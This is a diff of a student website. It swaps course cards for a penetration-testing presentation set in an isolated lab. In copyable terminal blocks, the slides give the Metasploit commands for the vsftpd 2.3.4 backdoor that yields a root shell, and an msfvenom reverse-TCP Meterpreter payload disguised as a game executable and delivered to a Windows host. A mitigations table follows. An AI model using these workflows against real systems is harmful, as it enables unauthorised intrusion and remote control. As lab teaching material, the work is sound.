-  <a class="subject-card" href="cs181l.html">
-    <span class="code">CS181L · LAB</span>
-    <span class="icon">📝</span>
-    <h3>ICT Lab</h3>
-    <p>MS Word basics, Insert tab, design, layout, WordArt, equations &amp; PowerPoint.</p>
-    <div class="meta"><span>Weeks 1–2 &amp; 4 · Lab04 done</span><span class="badge-count">3 notes</span></div>
-  </a>
+    <div class="grid-5 anim-item delay-3">
+      <div class="team-card leader-card">
+        <span class="leader-crown">★ LEADER</span>
+        <div class="team-avatar-lg">SA</div>
+        <h3 style="font-family:'Space Grotesk',sans-serif; font-size:1.1rem; color:#fff; margin-bottom:4px;">Saad Ahmad</h3>
+        <div style="font-family:'JetBrains Mono',monospace; font-size:0.75rem; color:var(--cyan); margin-bottom:10px;">Team Lead &amp; Exploitation</div>
+        <p style="font-size:0.82rem; color:var(--text-muted); line-height:1.45;">Project coordination, Metasploit console workflow, and architecture design.</p>
+      </div>
 
-  <a class="subject-card" href="cy104.html">
-    <span class="code">CY104 · THEORY</span>
-    <span class="icon">🔐</span>
-    <h3>Introduction to Cyber Security</h3>
-    <p>CIA triad, AAA &amp; attack frameworks · Social engineering, scams, identity &amp; insider threats.</p>
-    <div class="meta"><span>Lectures 1–3 · Course map</span><span class="badge-count">4 notes</span></div>
-  </a>
+      <div class="team-card">
+        <div class="team-avatar-lg">SA</div>
+        <h3 style="font-family:'Space Grotesk',sans-serif; font-size:1.1rem; color:#fff; margin-bottom:4px;">Soban Ali</h3>
+        <div style="font-family:'JetBrains Mono',monospace; font-size:0.75rem; color:#34d399; margin-bottom:10px;">Recon &amp; Enumeration</div>
+        <p style="font-size:0.82rem; color:var(--text-muted); line-height:1.45;">Nmap port scanning, service fingerprinting, and lab network setup.</p>
+      </div>
 
-  <a class="subject-card" href="cy104l.html">
-    <span class="code">CY104L · LAB</span>
-    <span class="icon">🛡️</span>
-    <h3>Cyber Security Lab</h3>
-    <p>Windows file types, CMD commands, virtualization &amp; Kali Linux.</p>
-    <div class="meta"><span>Labs 02–04 live · WSL screenshots</span><span class="badge-count">3 notes</span></div>
-  </a>
+      <div class="team-card">
+        <div class="team-avatar-lg">SM</div>
+        <h3 style="font-family:'Space Grotesk',sans-serif; font-size:1.1rem; color:#fff; margin-bottom:4px;">Saadullah Malik</h3>
+        <div style="font-family:'JetBrains Mono',monospace; font-size:0.75rem; color:#34d399; margin-bottom:10px;">Server Exploitation</div>
+        <p style="font-size:0.82rem; color:var(--text-muted); line-height:1.45;">Metasploitable 2 target validation and vsftpd 2.3.4 exploit execution.</p>
+      </div>
 
-  <a class="subject-card" href="el170.html">
-    <span class="code">EL170 · THEORY</span>
-    <span class="icon">📖</span>
-    <h3>Functional English</h3>
-    <p>Grammar core: parts of speech, clauses, the 4 phrase types, all 12 tenses, <b>paragraph writing</b>, cross-culture (Iceberg · Onion · Hofstede) &amp; formal email writing — plus Grammar Basics, a scored FE Quiz and the <b>🎯 MidZ</b> zone with <b>2 FE sample papers</b> (top-right of home).</p>
-    <div class="meta"><span>5 tabs + Grammar + FE Quiz + MidZ</span><span class="badge-count">7 notes</span></div>
-  </a>
+      <div class="team-card">
+        <div class="team-avatar-lg">MA</div>
+        <h3 style="font-family:'Space Grotesk',sans-serif; font-size:1.1rem; color:#fff; margin-bottom:4px;">M. Ali</h3>
+        <div style="font-family:'JetBrains Mono',monospace; font-size:0.75rem; color:#fb7185; margin-bottom:10px;">Payload Engineering</div>
+        <p style="font-size:0.82rem; color:var(--text-muted); line-height:1.45;">Generating Windows .exe payloads with msfvenom and HTTP staging.</p>
+      </div>
 
-  <a class="subject-card soon" href="#" onclick="return false;">
-    <span class="code">HU124 · THEORY</span>
-    <span class="icon">🕌</span>
-    <h3>Islamic Studies &amp; Ethics</h3>
-    <p>Courses on ethics and Islamic studies — notes incoming.</p>
-    <div class="meta"><span>No notes yet</span><span class="badge-count soon">Soon</span></div>
-  </a>
+      <div class="team-card">
+        <div class="team-avatar-lg">MU</div>
+        <h3 style="font-family:'Space Grotesk',sans-serif; font-size:1.1rem; color:#fff; margin-bottom:4px;">M. Umar</h3>
+        <div style="font-family:'JetBrains Mono',monospace; font-size:0.75rem; color:#fbbf24; margin-bottom:10px;">Handler &amp; Mitigation</div>
+        <p style="font-size:0.82rem; color:var(--text-muted); line-height:1.45;">Multi/handler reverse shell capture, verification, and security defenses.</p>
+      </div>
+    </div>
+  </section>
 
-  <a class="subject-card" href="ma216.html">
-    <span class="code">MA216 · THEORY</span>
-    <span class="icon">🧮</span>
-    <h3>Discrete Structures</h3>
-    <p>Propositions → quantifiers → equivalences → rules of inference → <b>methods of proof</b> (direct, contraposition, contradiction &amp; more).</p>
-    <div class="meta"><span>Lectures 1–9 live · Logic + Proofs track</span><span class="badge-count">5 notes</span></div>
-  </a>
+  <!-- SLIDE 3: PROJECT AIM & PENTESTING METHODOLOGY -->
+  <section class="slide" data-title="Project Aim">
+    <div class="eyebrow anim-item"><span>02 // PROJECT AIM &amp; METHODOLOGY</span></div>
+    <h2 class="slide-title anim-item delay-1">Aim: Performing Core Penetration Testing Steps</h2>
+    <p class="slide-subtitle anim-item delay-2">
+      Our primary objective is to execute standard penetration testing phases inside a controlled virtual lab and demonstrate how remote shell access is achieved across two practical experiments.
+    </p>
+
+    <div class="pipeline-row anim-item delay-3">
+      <div class="phase-box">
+        <div class="phase-num">PHASE 01</div>
+        <div class="phase-title">Reconnaissance</div>
+        <div class="phase-desc">Discover live hosts, open ports, and active service banners using Nmap.</div>
+        <span class="phase-tag">Exp 1: nmap -sV</span>
+      </div>
+      <div class="phase-box">
+        <div class="phase-num">PHASE 02</div>
+        <div class="phase-title">Vuln Analysis</div>
+        <div class="phase-desc">Match discovered service versions against known CVEs and Metasploit modules.</div>
+        <span class="phase-tag">Exp 1: search vsftpd</span>
+      </div>
+      <div class="phase-box">
+        <div class="phase-num">PHASE 03</div>
+        <div class="phase-title">Exploit &amp; Payload</div>
+        <div class="phase-desc">Configure exploit parameters or compile standalone reverse TCP executables.</div>
+        <span class="phase-tag">Exp 1 &amp; Exp 2</span>
+      </div>
+      <div class="phase-box">
+        <div class="phase-num">PHASE 04</div>
+        <div class="phase-title">Session Capture</div>
+        <div class="phase-desc">Establish remote command shells or catch inbound Meterpreter callbacks.</div>
+        <span class="phase-tag">multi/handler</span>
+      </div>
+      <div class="phase-box">
+        <div class="phase-num">PHASE 05</div>
+        <div class="phase-title">Post-Exploitation</div>
+        <div class="phase-desc">Verify privilege level, OS architecture, and network configuration on target.</div>
+        <span class="phase-tag">whoami / sysinfo</span>
+      </div>
+    </div>
+  </section>
+
+  <!-- SLIDE 4: LAB ARCHITECTURE & ENVIRONMENT -->
+  <section class="slide" data-title="Lab Setup">
+    <div class="eyebrow anim-item"><span>03 // LAB TOPOLOGY</span></div>
+    <h2 class="slide-title anim-item delay-1">Isolated Virtual Penetration Testing Lab</h2>
+    <p class="slide-subtitle anim-item delay-2">
+      All experiments were conducted safely within an isolated Host-Only / NAT virtual network to ensure zero external impact.
+    </p>
+
+    <div class="grid-3 anim-item delay-3">
+      <div class="glass-card" style="border-top: 3px solid var(--cyan);">
+        <span class="badge-pill badge-blue" style="margin-bottom:12px;">ATTACKER MACHINE</span>
+        <h3 style="font-family:'Space Grotesk',sans-serif; font-size:1.3rem; color:#fff; margin-bottom:8px;">Kali Linux</h3>
+        <p style="font-size:0.9rem; color:var(--text-muted); line-height:1.5; margin-bottom:14px;">
+          Primary offensive security workstation equipped with reconnaissance and exploitation suites.
+        </p>
+        <ul style="list-style:none; font-family:'JetBrains Mono',monospace; font-size:0.8rem; color:#cbd5e1; line-height:1.8;">
+          <li>▸ Nmap Service Scanner</li>
+          <li>▸ Metasploit Framework (msfconsole)</li>
+          <li>▸ msfvenom Payload Generator</li>
+          <li>▸ Python HTTP Staging Server</li>
+        </ul>
+      </div>
+
+      <div class="glass-card" style="border-top: 3px solid var(--emerald);">
+        <span class="badge-pill badge-green" style="margin-bottom:12px;">TARGET 01 (EXPERIMENT 1)</span>
+        <h3 style="font-family:'Space Grotesk',sans-serif; font-size:1.3rem; color:#fff; margin-bottom:8px;">Metasploitable 2 VM</h3>
+        <p style="font-size:0.9rem; color:var(--text-muted); line-height:1.5; margin-bottom:14px;">
+          Intentionally vulnerable Linux server hosting legacy network daemons for controlled testing.
+        </p>
+        <ul style="list-style:none; font-family:'JetBrains Mono',monospace; font-size:0.8rem; color:#cbd5e1; line-height:1.8;">
+          <li>▸ Service: vsftpd 2.3.4 (TCP 21)</li>
+          <li>▸ Module: vsftpd_234_backdoor</li>
+          <li>▸ Shell Vector: Bind Shell (TCP 6200)</li>
+          <li>▸ Privilege Obtained: root</li>
+        </ul>
+      </div>
+
+      <div class="glass-card" style="border-top: 3px solid var(--rose);">
+        <span class="badge-pill badge-red" style="margin-bottom:12px;">TARGET 02 (EXPERIMENT 2)</span>
+        <h3 style="font-family:'Space Grotesk',sans-serif; font-size:1.3rem; color:#fff; margin-bottom:8px;">Windows Target Host</h3>
+        <p style="font-size:0.9rem; color:var(--text-muted); line-height:1.5; margin-bottom:14px;">
+          Client endpoint used to test standalone binary execution and reverse TCP shell callbacks.
+        </p>
+        <ul style="list-style:none; font-family:'JetBrains Mono',monospace; font-size:0.8rem; color:#cbd5e1; line-height:1.8;">
+          <li>▸ Payload: windows/x64/meterpreter</li>
+          <li>▸ Artifact: shell.exe (PE Binary)</li>
+          <li>▸ Shell Vector: Reverse TCP (4444)</li>
+          <li>▸ Session: Interactive Meterpreter</li>
+        </ul>
+      </div>
+    </div>
+  </section>
+
+  <!-- SLIDE 5: EXPERIMENT 1 ARCHITECTURE (PARAGRAPH REMOVED AS REQUESTED) -->
+  <section class="slide" data-title="Exp 1 Overview">
+    <div class="eyebrow emerald anim-item"><span>04 // EXPERIMENT 1 — SERVER-SIDE EXPLOITATION</span></div>
+    <h2 class="slide-title anim-item delay-1" style="margin-bottom: 24px;">Exploiting vsftpd 2.3.4 on Metasploitable 2</h2>
+
+    <div class="arch-box anim-scale delay-2">
+      <svg viewBox="0 0 920 270" width="100%" style="max-width: 900px; height: auto;">
+        <defs>
+          <marker id="arrowBlue" markerWidth="10" markerHeight="10" refX="8" refY="3" orient="auto">
+            <path d="M0,0 L0,6 L9,3 z" fill="#38bdf8" />
+          </marker>
+          <marker id="arrowAmber" markerWidth="10" markerHeight="10" refX="8" refY="3" orient="auto">
+            <path d="M0,0 L0,6 L9,3 z" fill="#f59e0b" />
+          </marker>
+          <marker id="arrowGreen" markerWidth="10" markerHeight="10" refX="8" refY="3" orient="auto">
+            <path d="M0,0 L0,6 L9,3 z" fill="#10b981" />
+          </marker>
+        </defs>
+
+        <!-- Attacker Box -->
+        <rect x="25" y="35" width="245" height="195" rx="16" fill="#0f172a" stroke="#38bdf8" stroke-width="2" class="node-pulse-cyan" />
+        <text x="147" y="72" fill="#38bdf8" font-family="JetBrains Mono" font-size="12" font-weight="700" text-anchor="middle">ATTACKER HOST</text>
+        <text x="147" y="102" fill="#ffffff" font-family="Space Grotesk" font-size="20" font-weight="700" text-anchor="middle">Kali Linux</text>
+        <text x="147" y="136" fill="#94a3b8" font-family="JetBrains Mono" font-size="12" text-anchor="middle">nmap -sV -p 21</text>
+        <text x="147" y="160" fill="#94a3b8" font-family="JetBrains Mono" font-size="12" text-anchor="middle">msfconsole</text>
+        <text x="147" y="185" fill="#34d399" font-family="JetBrains Mono" font-size="11" text-anchor="middle">vsftpd_234_backdoor</text>
+
+        <!-- Target Box -->
+        <rect x="650" y="35" width="245" height="195" rx="16" fill="#0f172a" stroke="#10b981" stroke-width="2" class="node-pulse-green" />
+        <text x="772" y="72" fill="#34d399" font-family="JetBrains Mono" font-size="12" font-weight="700" text-anchor="middle">TARGET SERVER VM</text>
+        <text x="772" y="102" fill="#ffffff" font-family="Space Grotesk" font-size="20" font-weight="700" text-anchor="middle">Metasploitable 2</text>
+        <text x="772" y="136" fill="#94a3b8" font-family="JetBrains Mono" font-size="12" text-anchor="middle">Port 21: vsftpd 2.3.4</text>
+        <text x="772" y="160" fill="#fbbf24" font-family="JetBrains Mono" font-size="12" text-anchor="middle">Exploit Module Execution</text>
+        <text x="772" y="185" fill="#34d399" font-family="JetBrains Mono" font-size="11" text-anchor="middle">Port 6200: Root Shell</text>
+
+        <!-- Step 1 Arrow -->
+        <line x1="280" y1="68" x2="635" y2="68" stroke="#38bdf8" stroke-width="2.5" class="packet-flow-right" marker-end="url(#arrowBlue)" />
+        <text x="460" y="54" fill="#7dd3fc" font-family="JetBrains Mono" font-size="12" font-weight="600" text-anchor="middle">1. Service Scan: nmap -sV -p 21 &lt;TARGET_IP&gt;</text>
+
+        <!-- Step 2 Arrow -->
+        <line x1="280" y1="132" x2="635" y2="132" stroke="#f59e0b" stroke-width="2.5" class="packet-flow-right" marker-end="url(#arrowAmber)" />
+        <text x="460" y="118" fill="#fcd34d" font-family="JetBrains Mono" font-size="12" font-weight="600" text-anchor="middle">2. Exploit Payload Sent to Port 21</text>
+
+        <!-- Step 3 Arrow -->
+        <line x1="640" y1="196" x2="285" y2="196" stroke="#10b981" stroke-width="2.8" class="packet-flow-left" marker-end="url(#arrowGreen)" />
+        <text x="460" y="182" fill="#6ee7b7" font-family="JetBrains Mono" font-size="12" font-weight="600" text-anchor="middle">3. Bind Shell Connected: Root Shell on TCP 6200</text>
+      </svg>
+    </div>
+  </section>
+
+  <!-- SLIDE 6: EXPERIMENT 1 STEP-BY-STEP COMMANDS (FIXED TERMINAL ALIGNMENT) -->
+  <section class="slide" data-title="Exp 1 Commands">
+    <div class="eyebrow emerald anim-item"><span>05 // EXPERIMENT 1 — EXECUTION WORKFLOW</span></div>
+    <h2 class="slide-title anim-item delay-1">Step-by-Step Commands: vsftpd Exploitation</h2>
+    <p class="slide-subtitle anim-item delay-2">
+      From Nmap service discovery to configuring <code style="color:var(--cyan);">RHOSTS</code> and spawning a root shell inside <code style="color:var(--cyan);">msfconsole</code>.
+    </p>
+
+    <div class="grid-2 anim-item delay-3">
+      <div class="terminal">
+        <div class="terminal-header">
+          <div class="term-dots"><span></span><span></span><span></span></div>
+          <span class="term-title">kali@attacker:~ (Steps 1 – 4)</span>
+          <button class="copy-btn" onclick="copyCode('exp1-code', this)">Copy</button>
+        </div>
+        <div class="terminal-body" id="exp1-code">
+          <div class="term-line"><span class="t-comment"># Step 1: Enumerate FTP service version</span></div>
+          <div class="term-line"><span class="t-prompt">kali@kali:~$ </span><span class="t-cmd">nmap -sV -p 21 </span><span class="t-arg">&lt;TARGET_IP&gt;</span></div>
+          <div class="term-line"><span class="t-out">21/tcp open  ftp  vsftpd 2.3.4</span></div>
+          <div class="term-spacer"></div>
+          <div class="term-line"><span class="t-comment"># Step 2: Launch Metasploit &amp; search module</span></div>
+          <div class="term-line"><span class="t-prompt">kali@kali:~$ </span><span class="t-cmd">msfconsole -q</span></div>
+          <div class="term-line"><span class="t-msf">msf6 &gt; </span><span class="t-cmd">search vsftpd</span></div>
+          <div class="term-spacer"></div>
+          <div class="term-line"><span class="t-comment"># Step 3: Select module &amp; configure options</span></div>
+          <div class="term-line"><span class="t-msf">msf6 &gt; </span><span class="t-cmd">use exploit/unix/ftp/vsftpd_234_backdoor</span></div>
+          <div class="term-line"><span class="t-msf">msf6 exploit(vsftpd_234_backdoor) &gt; </span><span class="t-cmd">show options</span></div>
+          <div class="term-line"><span class="t-msf">msf6 exploit(vsftpd_234_backdoor) &gt; </span><span class="t-cmd">set RHOSTS </span><span class="t-arg">&lt;TARGET_IP&gt;</span></div>
+          <div class="term-spacer"></div>
+          <div class="term-line"><span class="t-comment"># Step 4: Execute exploit &amp; verify root shell</span></div>
+          <div class="term-line"><span class="t-msf">msf6 exploit(vsftpd_234_backdoor) &gt; </span><span class="t-cmd">run</span></div>
+          <div class="term-line"><span class="t-success">[*] Command shell session 1 opened</span></div>
+          <div class="term-line"><span class="t-cmd">whoami</span><span class="t-out">   # Output: root</span></div>
+          <div class="term-line"><span class="t-cmd">uname -a</span><span class="cursor-blink"></span></div>
+        </div>
+      </div>
+
+      <div style="display:flex; flex-direction:column; gap:13px;">
+        <div class="glass-card" style="padding:15px 20px;">
+          <div style="font-family:'JetBrains Mono',monospace; font-size:0.75rem; color:var(--cyan); font-weight:700;">01 // RECONNAISSANCE</div>
+          <div style="font-weight:600; color:#fff; margin:3px 0;">nmap -sV -p 21 &lt;TARGET_IP&gt;</div>
+          <div style="font-size:0.84rem; color:var(--text-muted);">Probes port 21 to confirm the target is running vulnerable <code style="color:#e2e8f0;">vsftpd 2.3.4</code>.</div>
+        </div>
+
+        <div class="glass-card" style="padding:15px 20px;">
+          <div style="font-family:'JetBrains Mono',monospace; font-size:0.75rem; color:var(--cyan); font-weight:700;">02 // MODULE DISCOVERY</div>
+          <div style="font-weight:600; color:#fff; margin:3px 0;">search vsftpd &amp; use exploit/...</div>
+          <div style="font-size:0.84rem; color:var(--text-muted);">Queries the local Metasploit exploit database and loads the Unix FTP module.</div>
+        </div>
+
+        <div class="glass-card" style="padding:15px 20px;">
+          <div style="font-family:'JetBrains Mono',monospace; font-size:0.75rem; color:var(--cyan); font-weight:700;">03 // PARAMETER CONFIGURATION</div>
+          <div style="font-weight:600; color:#fff; margin:3px 0;">show options &amp; set RHOSTS</div>
+          <div style="font-size:0.84rem; color:var(--text-muted);">Inspects required variables (<code style="color:#e2e8f0;">RHOSTS</code>, <code style="color:#e2e8f0;">RPORT 21</code>) and binds the target IP address.</div>
+        </div>
+
+        <div class="glass-card" style="padding:15px 20px; border-color: rgba(16,185,129,0.4);">
+          <div style="font-family:'JetBrains Mono',monospace; font-size:0.75rem; color:var(--emerald); font-weight:700;">04 // EXPLOITATION &amp; SHELL</div>
+          <div style="font-weight:600; color:#fff; margin:3px 0;">run → whoami (root)</div>
+          <div style="font-size:0.84rem; color:var(--text-muted);">Opens an unauthenticated root command shell directly over port 6200.</div>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- SLIDE 7: EXPERIMENT 2 ARCHITECTURE & MECHANISM -->
+  <section class="slide" data-title="Exp 2 Overview">
+    <div class="eyebrow rose anim-item"><span>06 // EXPERIMENT 2 — CLIENT-SIDE PAYLOAD DELIVERY</span></div>
+    <h2 class="slide-title anim-item delay-1">Reverse TCP Executable via msfvenom &amp; Handler</h2>
+    <p class="slide-subtitle anim-item delay-2">
+      Instead of attacking an open server port, <code style="color:#fb7185;">msfvenom</code> compiles a staged Meterpreter payload into <code style="color:#fb7185;">shell.exe</code>. When run on the target host, it connects outbound back to Kali Linux.
+    </p>
+
+    <div class="arch-box anim-scale delay-3">
+      <svg viewBox="0 0 920 270" width="100%" style="max-width: 900px; height: auto;">
+        <defs>
+          <marker id="arrowBlue2" markerWidth="10" markerHeight="10" refX="8" refY="3" orient="auto">
+            <path d="M0,0 L0,6 L9,3 z" fill="#38bdf8" />
+          </marker>
+          <marker id="arrowRose2" markerWidth="10" markerHeight="10" refX="8" refY="3" orient="auto">
+            <path d="M0,0 L0,6 L9,3 z" fill="#f43f5e" />
+          </marker>
+        </defs>
+
+        <!-- Attacker Box -->
+        <rect x="25" y="30" width="250" height="205" rx="16" fill="#0f172a" stroke="#38bdf8" stroke-width="2" class="node-pulse-cyan" />
+        <text x="150" y="65" fill="#38bdf8" font-family="JetBrains Mono" font-size="12" font-weight="700" text-anchor="middle">ATTACKER HOST</text>
+        <text x="150" y="95" fill="#ffffff" font-family="Space Grotesk" font-size="20" font-weight="700" text-anchor="middle">Kali Linux</text>
+        <text x="150" y="130" fill="#94a3b8" font-family="JetBrains Mono" font-size="11.5" text-anchor="middle">1) msfvenom (-f exe)</text>
+        <text x="150" y="154" fill="#94a3b8" font-family="JetBrains Mono" font-size="11.5" text-anchor="middle">2) python3 -m http.server</text>
+        <text x="150" y="178" fill="#fb7185" font-family="JetBrains Mono" font-size="11.5" font-weight="600" text-anchor="middle">3) exploit/multi/handler</text>
+        <text x="150" y="202" fill="#64748b" font-family="JetBrains Mono" font-size="11" text-anchor="middle">Listening on LPORT 4444</text>
+
+        <!-- Target Box -->
+        <rect x="645" y="30" width="250" height="205" rx="16" fill="#0f172a" stroke="#f43f5e" stroke-width="2" class="node-pulse-rose" />
+        <text x="770" y="65" fill="#fb7185" font-family="JetBrains Mono" font-size="12" font-weight="700" text-anchor="middle">TARGET CLIENT HOST</text>
+        <text x="770" y="95" fill="#ffffff" font-family="Space Grotesk" font-size="20" font-weight="700" text-anchor="middle">Windows Endpoint</text>
+        <text x="770" y="130" fill="#94a3b8" font-family="JetBrains Mono" font-size="11.5" text-anchor="middle">Downloads shell.exe</text>
+        <text x="770" y="154" fill="#fbbf24" font-family="JetBrains Mono" font-size="11.5" text-anchor="middle">User Executes Binary</text>
+        <text x="770" y="178" fill="#fb7185" font-family="JetBrains Mono" font-size="11.5" font-weight="600" text-anchor="middle">Outbound TCP Callback</text>
+        <text x="770" y="202" fill="#64748b" font-family="JetBrains Mono" font-size="11" text-anchor="middle">Connects to &lt;KALI_IP&gt;:4444</text>
+
+        <!-- Step 1 Arrow -->
+        <line x1="285" y1="68" x2="630" y2="68" stroke="#38bdf8" stroke-width="2.5" class="packet-flow-right" marker-end="url(#arrowBlue2)" />
+        <text x="460" y="54" fill="#7dd3fc" font-family="JetBrains Mono" font-size="12" font-weight="600" text-anchor="middle">1. Payload Delivery: GTA-7.exe via HTTP (Port 8080)</text>
+
+        <!-- Step 2 Dashed Note -->
+        <line x1="285" y1="132" x2="635" y2="132" stroke="#64748b" stroke-width="1.8" stroke-dasharray="5 5" />
+        <rect x="335" y="116" width="250" height="30" rx="8" fill="#1e293b" stroke="#475569" />
+        <text x="460" y="135" fill="#fcd34d" font-family="JetBrains Mono" font-size="11.5" font-weight="600" text-anchor="middle">2. Execution on Target Host</text>
+
+        <!-- Step 3 Arrow -->
+        <line x1="635" y1="196" x2="290" y2="196" stroke="#f43f5e" stroke-width="2.8" class="packet-flow-left" marker-end="url(#arrowRose2)" />
+        <text x="460" y="182" fill="#fda4af" font-family="JetBrains Mono" font-size="12" font-weight="600" text-anchor="middle">3. Reverse Meterpreter Session Opened (Port 4444)</text>
+      </svg>
+    </div>
+  </section>
+
+  <!-- SLIDE 8: EXPERIMENT 2 STEP-BY-STEP COMMANDS (FIXED TERMINAL ALIGNMENT) -->
+  <section class="slide" data-title="Exp 2 Commands">
+    <div class="eyebrow rose anim-item"><span>07 // EXPERIMENT 2 — EXECUTION WORKFLOW</span></div>
+    <h2 class="slide-title anim-item delay-1">Step-by-Step Commands: msfvenom &amp; Handler</h2>
+    <p class="slide-subtitle anim-item delay-2">
+      Generating the standalone Windows binary, staging it over HTTP, and catching the incoming Meterpreter shell.
+    </p>
+
+    <div class="grid-2 anim-item delay-3">
+      <div class="terminal">
+        <div class="terminal-header">
+          <div class="term-dots"><span></span><span></span><span></span></div>
+          <span class="term-title">kali@attacker:~ (Payload &amp; Listener)</span>
+          <button class="copy-btn" onclick="copyCode('exp2-code', this)">Copy</button>
+        </div>
+        <div class="terminal-body" id="exp2-code">
+          <div class="term-line"><span class="t-comment"># Step 1: Check Kali IP &amp; generate Windows .exe</span></div>
+          <div class="term-line"><span class="t-prompt">kali@kali:~$ </span><span class="t-cmd">ip a</span></div>
+          <div class="term-line"><span class="t-prompt">kali@kali:~$ </span><span class="t-cmd">msfvenom -p windows/x64/meterpreter/reverse_tcp \</span></div>
+          <div class="term-line"><span class="t-cmd">             </span><span class="t-arg">LHOST=&lt;KALI_IP&gt; LPORT=4444 </span><span class="t-cmd">-f exe -o GTA-7.exe</span></div>
+          <div class="term-spacer"></div>
+          <div class="term-line"><span class="t-comment"># Step 2: Host payload for target download</span></div>
+          <div class="term-line"><span class="t-prompt">share GTA-7.exe </span><span class="t-cmd"></span></div>
+          <div class="term-spacer"></div>
+          <div class="term-line"><span class="t-comment"># Step 3: Start Metasploit multi/handler</span></div>
+          <div class="term-line"><span class="t-msf">msf6 &gt; </span><span class="t-cmd">use exploit/multi/handler</span></div>
+          <div class="term-line"><span class="t-msf">msf6 exploit(multi/handler) &gt; </span><span class="t-cmd">set PAYLOAD windows/x64/meterpreter/reverse_tcp</span></div>
+          <div class="term-line"><span class="t-msf">msf6 exploit(multi/handler) &gt; </span><span class="t-cmd">set LHOST </span><span class="t-arg">&lt;KALI_IP&gt;</span></div>
+          <div class="term-line"><span class="t-msf">msf6 exploit(multi/handler) &gt; </span><span class="t-cmd">set LPORT </span><span class="t-arg">4444</span></div>
+          <div class="term-line"><span class="t-msf">msf6 exploit(multi/handler) &gt; </span><span class="t-cmd">run</span></div>
+          <div class="term-spacer"></div>
+          <div class="term-line"><span class="t-comment"># Step 4: Run GTA-7.exe on target &amp; enumerate</span></div>
+          <div class="term-line"><span class="t-success">[*] Meterpreter session 1 opened</span></div>
+          <div class="term-line"><span class="t-msf">meterpreter &gt; </span><span class="t-cmd">sysinfo</span></div>
+          <div class="term-line"><span class="t-msf">meterpreter &gt; </span><span class="t-cmd">getuid</span></div>
+          <div class="term-line"><span class="t-msf">meterpreter &gt; </span><span class="t-cmd">ipconfig</span><span class="cursor-blink"></span></div>
+        </div>
+      </div>
+
+      <div style="display:flex; flex-direction:column; gap:13px;">
+        <div class="glass-card" style="padding:15px 20px;">
+          <div style="font-family:'JetBrains Mono',monospace; font-size:0.75rem; color:#fb7185; font-weight:700;">01 // PAYLOAD GENERATION</div>
+          <div style="font-weight:600; color:#fff; margin:3px 0;">msfvenom -p windows/x64/meterpreter/reverse_tcp</div>
+          <div style="font-size:0.84rem; color:var(--text-muted);">Embeds attacker <code style="color:#e2e8f0;">LHOST</code> and <code style="color:#e2e8f0;">LPORT</code> directly inside a standalone PE executable (<code style="color:#e2e8f0;">-f exe</code>).</div>
+        </div>
+
+        <div class="glass-card" style="padding:15px 20px;">
+          <div style="font-family:'JetBrains Mono',monospace; font-size:0.75rem; color:#fb7185; font-weight:700;">02 // ARTIFACT DELIVERY</div>
+          <div style="font-weight:600; color:#fff; margin:3px 0;">Using USB or Server</div>
+          <div style="font-size:0.84rem; color:var(--text-muted);">Spins up a lightweight web server or share with USB so the target Windows Host can download <code style="color:#e2e8f0;">GTA-7.exe</code>.</div>
+        </div>
+
+        <div class="glass-card" style="padding:15px 20px;">
+          <div style="font-family:'JetBrains Mono',monospace; font-size:0.75rem; color:#fb7185; font-weight:700;">03 // HANDLER LISTENER</div>
+          <div style="font-weight:600; color:#fff; margin:3px 0;">use exploit/multi/handler</div>
+          <div style="font-size:0.84rem; color:var(--text-muted);">Mirrors the exact payload, <code style="color:#e2e8f0;">LHOST</code>, and <code style="color:#e2e8f0;">LPORT</code> to receive the incoming TCP connection.</div>
+        </div>
+
+        <div class="glass-card" style="padding:15px 20px; border-color: rgba(244,63,94,0.4);">
+          <div style="font-family:'JetBrains Mono',monospace; font-size:0.75rem; color:var(--emerald); font-weight:700;">04 // POST-EXPLOITATION</div>
+          <div style="font-weight:600; color:#fff; margin:3px 0;">sysinfo • getuid • ipconfig</div>
+          <div style="font-size:0.84rem; color:var(--text-muted);">Confirms active Meterpreter control over the target OS, user context, and network interfaces.</div>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- SLIDE 9: COMPARATIVE ANALYSIS & MITIGATIONS -->
+  <section class="slide" data-title="Comparison & Defense">
+    <div class="eyebrow anim-item"><span>08 // COMPARATIVE ANALYSIS &amp; DEFENSE</span></div>
+    <h2 class="slide-title anim-item delay-1">Attack Vector Comparison &amp; Mitigations</h2>
+    <p class="slide-subtitle anim-item delay-2">
+      Contrasting server-side service exploitation against client-side reverse shells—and how defenders block both techniques.
+    </p>
+
+    <table class="comp-table anim-item delay-3">
+      <thead>
+        <tr>
+          <th>Evaluation Criteria</th>
+          <th>Experiment 1: vsftpd 2.3.4 Exploitation</th>
+          <th>Experiment 2: msfvenom .exe Payload</th>
+        </tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td>Pentesting Phase</td>
+          <td>Service Enumeration &amp; Direct Exploitation</td>
+          <td>Payload Engineering &amp; Client-Side Execution</td>
+        </tr>
+        <tr>
+          <td>Attack Vector</td>
+          <td>Exposed FTP Daemon (TCP Port 21)</td>
+          <td>Standalone Windows Executable (<code style="color:#fb7185;">GTA-7.exe</code>)</td>
+        </tr>
+        <tr>
+          <td>Connection Type</td>
+          <td><span class="badge-pill badge-green">Bind Shell</span> Attacker connects to Target Port 6200</td>
+          <td><span class="badge-pill badge-red">Reverse Shell</span> Target connects to Attacker Port 4444</td>
+        </tr>
+        <tr>
+          <td>Firewall Behavior</td>
+          <td>Blocked if inbound traffic to Port 6200 is filtered</td>
+          <td>Evades inbound firewalls via outbound TCP connection</td>
+        </tr>
+        <tr>
+          <td>Defensive Mitigations</td>
+          <td>Patch/upgrade vsftpd, verify SHA-256 checksums, restrict FTP ports</td>
+          <td>Modern EDR/AV behavioral detection, AppLocker allowlisting, user training</td>
+        </tr>
+      </tbody>
+    </table>
+  </section>
+
+  <!-- SLIDE 10: CONCLUSION & Q&A -->
+  <section class="slide" data-title="Conclusion">
+    <div class="eyebrow emerald anim-item"><span>09 // CONCLUSION</span></div>
+    <h2 class="slide-title anim-item delay-1">Summary &amp; Key Takeaways</h2>
+
+    <div class="glass-card anim-item delay-2" style="border-left: 4px solid var(--cyan); margin: 12px 0 28px; padding: 26px 30px;">
+      <p style="font-size: 1.18rem; line-height: 1.65; color: #f8fafc;">
+        “Both experiments demonstrated how penetration testing steps—from reconnaissance and service enumeration to exploitation and post-exploitation—are applied in practice using the Metasploit Framework. Keeping systems secure requires timely software updates, strong firewall rules, and active endpoint protection.”
+      </p>
+    </div>
+
+    <div class="grid-3 anim-item delay-3">
+      <div class="glass-card" style="padding:18px 20px;">
